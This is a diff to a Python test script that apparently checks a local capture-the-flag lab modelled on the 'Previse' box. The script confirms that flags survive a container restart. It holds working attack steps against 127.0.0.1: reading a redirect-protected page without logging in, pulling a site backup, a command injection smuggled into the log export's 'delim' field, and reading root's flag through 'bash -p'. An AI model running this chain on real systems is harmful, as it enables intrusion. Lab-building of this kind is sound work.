@@ -1,6 +1,8 @@
 #!/usr/bin/env python3
 import json
 import re
+import zipfile
+from io import BytesIO
 from pathlib import Path
 
 import paramiko
@@ -10,11 +12,18 @@ LAB = Path(__file__).resolve().parents[1]
 BASE = "http://127.0.0.1:18080"
 PASSWORD = "ilovecody112235!"
 MANIFEST = json.loads((LAB / "flags/releases/0.1.0.json").read_text())
+HTTP_RESPONSE_FLAG = MANIFEST["flags"]["http_response"]
+BACKUP_FLAG = MANIFEST["flags"]["backup"]
+WWW_DATA_FLAG = MANIFEST["flags"]["www_data"]
 USER_FLAG = MANIFEST["flags"]["user"]
 ROOT_FLAG = MANIFEST["flags"]["root"]
 
 
 def main():
+    protected = requests.get(BASE + "/accounts.php", allow_redirects=False, timeout=10)
+    assert protected.status_code == 302
+    assert HTTP_RESPONSE_FLAG in protected.text
+
     session = requests.Session()
     response = session.post(
         BASE + "/login.php",
@@ -27,6 +36,13 @@ def main():
 
     files = session.get(BASE + "/files.php", timeout=10)
     assert files.status_code == 200 and "siteBackup.zip" in files.text
+    backup_match = re.search(r'href="download.php\?file=(\d+)">siteBackup\.zip</a>', files.text)
+    assert backup_match, "siteBackup.zip missing after restart"
+    backup = session.get(BASE + "/download.php", params={"file": backup_match.group(1)}, timeout=15)
+    assert backup.status_code == 200
+    with zipfile.ZipFile(BytesIO(backup.content)) as archive:
+        assert BACKUP_FLAG in archive.read("deployment-notes.txt").decode("utf-8")
+
     match = re.search(r'href="download.php\?file=(\d+)">proof\.php</a>', files.text)
     assert match, "uploaded file did not survive container restart"
     uploaded = session.get(BASE + "/download.php", params={"file": match.group(1)}, timeout=10)
@@ -35,6 +51,13 @@ def main():
 
     log_export = session.post(BASE + "/logs.php", data={"delim": "comma"}, timeout=15)
     assert log_export.status_code == 200 and b"ttpwebtest" in log_export.content
+    service_flag = session.post(
+        BASE + "/logs.php",
+        data={"delim": "comma; cat /var/www/.private/processing.flag > /var/www/out.log"},
+        timeout=15,
+    )
+    assert service_flag.status_code == 200
+    assert service_flag.content.decode("utf-8").strip() == WWW_DATA_FLAG
 
     ssh = paramiko.SSHClient()
     ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
@@ -57,7 +80,7 @@ def main():
     _, stdout, stderr = ssh.exec_command("/bin/bash -p -c 'cat /root/root.txt'", timeout=10)
     assert stdout.read().decode().strip() == ROOT_FLAG, stderr.read().decode()
     ssh.close()
-    print("Previse account, uploaded file, access log, SSH and Root Flag survived container restart.")
+    print("Previse HTTP, backup, www-data, SSH and Root Flags survived container restart.")
 
 
 if __name__ == "__main__":
